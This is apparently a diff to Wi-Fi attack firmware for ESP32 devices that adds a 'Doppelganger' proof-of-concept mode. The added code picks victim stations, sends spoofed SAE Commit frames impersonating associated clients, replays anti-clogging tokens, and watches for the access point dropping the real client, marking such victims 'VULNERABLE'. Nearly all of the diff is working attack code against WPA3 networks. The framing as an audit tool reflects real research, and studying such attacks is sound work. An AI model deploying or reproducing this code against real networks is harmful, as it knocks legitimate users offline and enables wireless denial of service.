@@ -2784,6 +2784,8 @@ void WiFiScan::StartScan(uint8_t scan_mode, uint16_t color) {
   else if ((scan_mode == WIFI_SCAN_SAE_COMMIT) || (scan_mode == WIFI_ATTACK_SAE_COMMIT) ||
            (scan_mode == WIFI_ATTACK_COOKIE_GUZZLER))
     RunSAEScan(scan_mode, color);
+  else if (scan_mode == WIFI_ATTACK_DOPPELGANGER)
+    RunDoppelScan(scan_mode, color);
   else if (scan_mode == WIFI_SCAN_DETECT_FOLLOW) {
     #ifdef HAS_BT
       RunBluetoothScan(scan_mode, color);
@@ -3228,6 +3230,7 @@ void WiFiScan::StopScan(uint8_t scan_mode) {
   (currentScanMode == WIFI_ATTACK_SLEEP_TARGETED) ||
   (currentScanMode == WIFI_ATTACK_SAE_COMMIT) ||
   (currentScanMode == WIFI_ATTACK_COOKIE_GUZZLER) ||
+  (currentScanMode == WIFI_ATTACK_DOPPELGANGER) ||
   (currentScanMode == WIFI_ATTACK_MIMIC) ||
   (currentScanMode == WIFI_ATTACK_RICK_ROLL) ||
   (currentScanMode == WIFI_ATTACK_FUNNY_BEACON) ||
@@ -9017,6 +9020,282 @@ void WiFiScan::guzzlerAttackLoop(uint32_t currentTime) {
   #endif
 }
 
+/* ---------------------------------------------------------------------------
+ * Doppelganger PoC (WIFI_ATTACK_DOPPELGANGER)
+ *
+ * Replays an SAE Commit impersonating an already-associated station and
+ * watches for the paper's signature: the AP tears down the operating
+ * client's state without any deauth on air. Verdicts come from the pure
+ * state machine in Doppelganger.h; this layer only paces TX, classifies
+ * received frames into events, and renders.
+ * ------------------------------------------------------------------------- */
+void WiFiScan::RunDoppelScan(uint8_t scan_mode, uint16_t color) {
+  if (scan_mode != WIFI_ATTACK_DOPPELGANGER) return;
+
+  this->setLEDMode(MODE_SNIFF);
+  this->initMbedtls(); // sendSAECommitFrame draws random SAE scalars/points
+
+  // Build the victim list once from the current target selection. Guided
+  // attack plans drive it through the per-AP scope; plain CLI/menu starts
+  // use selected stations, falling back to every station of a selected AP.
+  extern LinkedList<AccessPoint>* access_points;
+  this->doppel_target_count = 0;
+  const uint32_t now_ms = millis();
+  const bool guided = this->guided_attack_profile;
+
+  for (int i = 0; i < access_points->size() && this->doppel_target_count < MAX_DOPPEL_TARGETS; i++) {
+    const AccessPoint ap = access_points->get(i);
+    if (!ap.selected) continue;
+
+    // In guided plans an AP set to BROADCAST (or without station scope) has
+    // no doppelgänger semantics; skip it.
+    const bool all_stations = !guided || ap.attack_scope == ATTACK_AP_SCOPE_ALL_STATIONS;
+    const bool pick_stations = guided && ap.attack_scope == ATTACK_AP_SCOPE_PICK_STATIONS;
+    if (guided && !all_stations && !pick_stations) continue;
+
+    bool any_selected_station = false;
+    if (!guided) {
+      for (int x = 0; x < ap.stations->size(); x++)
+        if (stations->get(ap.stations->get(x)).selected) { any_selected_station = true; break; }
+    }
+
+    for (int x = 0; x < ap.stations->size() && this->doppel_target_count < MAX_DOPPEL_TARGETS; x++) {
+      const Station st = stations->get(ap.stations->get(x));
+      if (pick_stations || (!guided && any_selected_station)) {
+        if (!st.selected) continue;
+      }
+      // Skip broadcast/multicast, the AP itself, and duplicates.
+      if (st.mac[0] & 0x01) continue;
+      bool dup = this->mac_cmp(st.mac, ap.bssid);
+      for (uint8_t d = 0; !dup && d < this->doppel_target_count; d++)
+        dup = this->mac_cmp(st.mac, this->doppel_targets[d].victim);
+      if (dup) continue;
+
+      DoppelTarget* tgt = &this->doppel_targets[this->doppel_target_count++];
+      memcpy(tgt->victim, st.mac, 6);
+      memcpy(tgt->bssid, ap.bssid, 6);
+      tgt->channel = ap.channel;
+      const String name = ap.essid.length() ? ap.essid : macToString(ap.bssid);
+      strncpy(tgt->essid, name.c_str(), sizeof(tgt->essid) - 1);
+      tgt->essid[sizeof(tgt->essid) - 1] = '\0';
+      tgt->last_tx_ms = 0;
+      Doppelganger::init_session(tgt->sess, now_ms);
+    }
+  }
+
+  #ifdef HAS_SCREEN
+    this->setupScanDisplayArea(TFT_BLACK, color);
+    #ifdef HAS_FULL_SCREEN
+      display_obj.tft.fillRect(0,16,SCREEN_WIDTH,16, color);
+      display_obj.tft.drawCentreString(F("Doppelganger"),SCREEN_WIDTH / 2,16,2);
+    #endif
+    // Exit lives on the dedicated Exit button only: no touch-to-exit banner
+    // (same contract as Cookie Guzzler). "-" / "+" re-arm the verdicts.
+    this->prepareScanStage(TFT_GREEN, TFT_BLACK, false);
+    display_obj.tftDrawChannelScaleButtons(set_channel, false);
+    display_obj.tftDrawExitScaleButtons(false);
+  #endif
+
+  esp_wifi_init(&cfg);
+  #ifdef HAS_IDF_3
+    esp_wifi_set_country(&country);
+    esp_event_loop_create_default();
+  #endif
+  this->setWiFiMode(WIFI_MODE_STA, beaconSnifferCallback);
+  this->changeChannel(this->doppel_target_count ? this->doppel_targets[0].channel : this->set_channel);
+  this->wifi_initialized = true;
+  this->doppel_last_serial_ms = 0;
+  this->doppel_act_valid = false;
+  this->current_act_len = 0; // never echo a token from a previous scan
+  initTime = millis();
+}
+
+void WiFiScan::doppelRx(const uint8_t* frame, size_t len, const uint8_t* src_addr,
+                        const uint8_t* dst_addr, uint8_t type) {
+  if (this->doppel_target_count == 0) return;
+  const uint32_t now = millis();
+
+  for (uint8_t t = 0; t < this->doppel_target_count; t++) {
+    DoppelTarget* tgt = &this->doppel_targets[t];
+    const bool src_ap = this->mac_cmp(src_addr, tgt->bssid);
+    const bool src_vic = this->mac_cmp(src_addr, tgt->victim);
+    const bool dst_ap = this->mac_cmp(dst_addr, tgt->bssid);
+    const bool dst_vic = this->mac_cmp(dst_addr, tgt->victim);
+
+    if (type == WIFI_PKT_MGMT) {
+      // SAE Commit from the AP to the victim address: our competing
+      // instance's response once we have actually sent something.
+      if (len >= 30 && frame[0] == 0xB0 && frame[24] == 0x03 && frame[26] == 0x01 &&
+          src_ap && dst_vic) {
+        if (tgt->sess.commits == 0) continue;
+        const uint16_t status = this->le16(frame + 28);
+        if (status == 0) {
+          Doppelganger::apply_event(tgt->sess, Doppelganger::E_AP_COMMIT_OK, now);
+        } else if (status == 76) {
+          // Anti-clogging token lives after the first 32 bytes (same layout
+          // getSAEACT assumes); cache it so the next commit answers it.
+          const size_t token_len = len - 32;
+          if (token_len > 0 && token_len <= UINT16_MAX) {
+            if (current_act) free(current_act);
+            current_act = (uint8_t*)malloc(token_len);
+            if (current_act) {
+              memcpy(current_act, frame + 32, token_len);
+              this->current_act_len = (int)token_len;
+              memcpy(this->doppel_act_bssid, src_addr, 6);
+              this->doppel_act_valid = true;
+            }
+          }
+          Doppelganger::apply_event(tgt->sess, Doppelganger::E_AP_COMMIT_ACT, now);
+        } else {
+          Doppelganger::apply_event(tgt->sess, Doppelganger::E_AP_COMMIT_FAIL, now);
+        }
+      }
+      // Deauth/Disassoc between victim and AP: the kill signature if our
+      // competing instance was live.
+      else if ((frame[0] == 0xC0 || frame[0] == 0xA0) &&
+               ((src_ap && dst_vic) || (src_vic && dst_ap))) {
+        Doppelganger::apply_event(tgt->sess, Doppelganger::E_VICTIM_DISCONNECT, now);
+      }
+    }
+    else if (type == WIFI_PKT_DATA && len >= 16) {
+      // Any data frame touching the victim (uplink, downlink, or via WDS
+      // addr3) proves it is still associated and serving traffic.
+      if (this->mac_cmp(frame + 4, tgt->victim) ||
+          this->mac_cmp(frame + 10, tgt->victim) ||
+          this->mac_cmp(frame + 16, tgt->victim))
+        Doppelganger::apply_event(tgt->sess, Doppelganger::E_VICTIM_ALIVE, now);
+    }
+  }
+}
+
+void WiFiScan::doppelAttackLoop(uint32_t currentTime) {
+  #if defined(HAS_ILI9341) || (defined(MARAUDER_MINI_V3) && !defined(DUAL_MINI_C5)) || \
+      defined(MARAUDER_CARDPUTER) || defined(MARAUDER_CARDPUTER_ADV)
+    // Exit ends the attack; "-" or "+" re-arm every verdict for another run.
+    const int8_t doppel_button = this->checkAnalyzerButtons(currentTime);
+    if (doppel_button == CHAN_MINUS_INDEX || doppel_button == CHAN_PLUS_INDEX) {
+      for (uint8_t t = 0; t < this->doppel_target_count; t++) {
+        Doppelganger::init_session(this->doppel_targets[t].sess, currentTime);
+        this->doppel_targets[t].last_tx_ms = 0;
+      }
+      this->last_ui_update = 0;
+    }
+    else if (doppel_button == EXIT_BUTTON_INDEX) {
+      this->StartScan(WIFI_SCAN_OFF);
+      this->orient_display = true;
+      return;
+    }
+  #endif
+
+  // One competing commit per victim every EXCHANGE_INTERVAL_MS.
+  for (uint8_t t = 0; t < this->doppel_target_count; t++) {
+    DoppelTarget* tgt = &this->doppel_targets[t];
+    if (currentTime - tgt->last_tx_ms < Doppelganger::EXCHANGE_INTERVAL_MS) continue;
+    if (this->set_channel != tgt->channel) this->changeChannel(tgt->channel);
+    const bool echo_act = this->doppel_act_valid && this->mac_cmp(this->doppel_act_bssid, tgt->bssid);
+    if (this->sendSAECommitFrame(tgt->bssid, tgt->victim, echo_act))
+      Doppelganger::apply_event(tgt->sess, Doppelganger::E_COMMIT_TX, millis());
+    tgt->last_tx_ms = currentTime;
+    delay(1); // yield so touch/sniffer stay responsive
+  }
+
+  // Serial audit: one line per victim per second.
+  if (currentTime - this->doppel_last_serial_ms >= 1000) {
+    this->doppel_last_serial_ms = currentTime;
+    for (uint8_t t = 0; t < this->doppel_target_count; t++) {
+      DoppelTarget* tgt = &this->doppel_targets[t];
+      const Doppelganger::Verdict v = Doppelganger::refresh(tgt->sess, currentTime);
+      char macs[18];
+      snprintf(macs, sizeof(macs), "%02X:%02X:%02X:%02X:%02X:%02X",
+               tgt->victim[0], tgt->victim[1], tgt->victim[2],
+               tgt->victim[3], tgt->victim[4], tgt->victim[5]);
+      char line[128];
+      snprintf(line, sizeof(line), "DOPPEL %s %s %s tx=%lu apok=%lu act=%lu fail=%lu alive_age=%lus",
+               tgt->essid, macs, Doppelganger::verdict_str(v),
+               (unsigned long)tgt->sess.commits, (unsigned long)tgt->sess.ap_ok,
+               (unsigned long)tgt->sess.ap_act, (unsigned long)tgt->sess.ap_fail,
+               tgt->sess.last_alive_ms ? (unsigned long)((currentTime - tgt->sess.last_alive_ms) / 1000) : 0);
+      Serial.println(line);
+    }
+  }
+
+  #ifdef HAS_SCREEN
+    if (currentTime - this->last_ui_update >= 1000) {
+      this->last_ui_update = millis();
+
+      display_obj.tft.fillRect(0,
+                              (STATUS_BAR_WIDTH * 2) + 1 + EXT_BUTTON_WIDTH,
+                              TFT_WIDTH,
+                              TFT_HEIGHT - STATUS_BAR_WIDTH + 1,
+                              TFT_BLACK);
+
+      #ifndef HAS_MINI_SCREEN
+        display_obj.tft.setCursor(0, (STATUS_BAR_WIDTH * 3) + CHAR_WIDTH + EXT_BUTTON_WIDTH);
+        display_obj.tft.setTextSize(2);
+      #else
+        display_obj.tft.setCursor(0, (STATUS_BAR_WIDTH * 2) + CHAR_WIDTH + EXT_BUTTON_WIDTH);
+        display_obj.tft.setTextSize(1);
+      #endif
+
+      if (this->doppel_target_count == 0) {
+        display_obj.tft.setTextColor(TFT_ORANGE, TFT_BLACK);
+        display_obj.tft.println(F("No victim targets"));
+        display_obj.tft.setTextColor(TFT_SILVER, TFT_BLACK);
+        display_obj.tft.setTextSize(1);
+        display_obj.tft.println(F("Select AP + station(s)"));
+        return;
+      }
+
+      #ifndef HAS_MINI_SCREEN
+        display_obj.tft.setTextSize(1);
+        display_obj.tft.setTextColor(TFT_SILVER, TFT_BLACK);
+        display_obj.tft.println(F("victim MAC / verdict   -/+ re-arm"));
+        display_obj.tft.setTextSize(2);
+      #else
+        display_obj.tft.setTextSize(1);
+        display_obj.tft.setTextColor(TFT_SILVER, TFT_BLACK);
+        display_obj.tft.println(F("victim / verdict (btns: re-arm)"));
+      #endif
+
+      for (uint8_t t = 0; t < this->doppel_target_count; t++) {
+        DoppelTarget* tgt = &this->doppel_targets[t];
+        const Doppelganger::Verdict v = tgt->sess.verdict;
+
+        char macs[18];
+        snprintf(macs, sizeof(macs), "%02X:%02X:%02X:%02X:%02X:%02X",
+                 tgt->victim[0], tgt->victim[1], tgt->victim[2],
+                 tgt->victim[3], tgt->victim[4], tgt->victim[5]);
+
+        uint16_t color = TFT_WHITE;
+        switch (v) {
+          case Doppelganger::V_PROBING:
+          case Doppelganger::V_OBSERVING: color = TFT_YELLOW; break;
+          case Doppelganger::V_NO_RESPONSE: color = TFT_SILVER; break;
+          case Doppelganger::V_VULNERABLE: color = TFT_RED; break;
+          case Doppelganger::V_SURVIVED: color = TFT_GREEN; break;
+          case Doppelganger::V_NO_BASELINE: color = TFT_CYAN; break;
+          default: break;
+        }
+
+        #ifndef HAS_MINI_SCREEN
+          display_obj.tft.setTextSize(1);
+          display_obj.tft.setTextColor(TFT_CYAN, TFT_BLACK);
+          display_obj.tft.println(String(macs) + " " + tgt->essid);
+          display_obj.tft.setTextSize(2);
+          display_obj.tft.setTextColor(color, TFT_BLACK);
+          display_obj.tft.println(Doppelganger::verdict_str(v));
+        #else
+          display_obj.tft.setTextSize(1);
+          display_obj.tft.setTextColor(TFT_CYAN, TFT_BLACK);
+          display_obj.tft.print(String(macs) + " ");
+          display_obj.tft.setTextColor(color, TFT_BLACK);
+          display_obj.tft.println(Doppelganger::verdict_str(v));
+        #endif
+      }
+    }
+  #endif
+}
+
 inline uint16_t WiFiScan::le16(const uint8_t *p) {
   return (uint16_t)p[0] | ((uint16_t)p[1] << 8);
 }
@@ -9533,6 +9812,11 @@ void WiFiScan::beaconSnifferCallback(void* buf, wifi_promiscuous_pkt_type_t type
         buffer_obj.append(snifferPacket, len);
       }
     }
+  }
+  else if (wifi_scan_obj.currentScanMode == WIFI_ATTACK_DOPPELGANGER) {
+    // Competing-SAE audit: classify every frame (management AND data) into
+    // per-victim verdict events. No pcap/display stream for this attack.
+    wifi_scan_obj.doppelRx(snifferPacket->payload, len, src_addr, dst_addr, type);
   }
   else if ((wifi_scan_obj.currentScanMode == WIFI_SCAN_SAE_COMMIT) ||
            (wifi_scan_obj.currentScanMode == WIFI_ATTACK_SAE_COMMIT) ||
@@ -13439,6 +13723,9 @@ void WiFiScan::main(uint32_t currentTime)
   }
   else if (currentScanMode == WIFI_ATTACK_COOKIE_GUZZLER) {
     this->guzzlerAttackLoop(currentTime);
+  }
+  else if (currentScanMode == WIFI_ATTACK_DOPPELGANGER) {
+    this->doppelAttackLoop(currentTime);
   }
   else if (currentScanMode == WIFI_ATTACK_DEAUTH) {
     uint8_t broadcast_mac[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
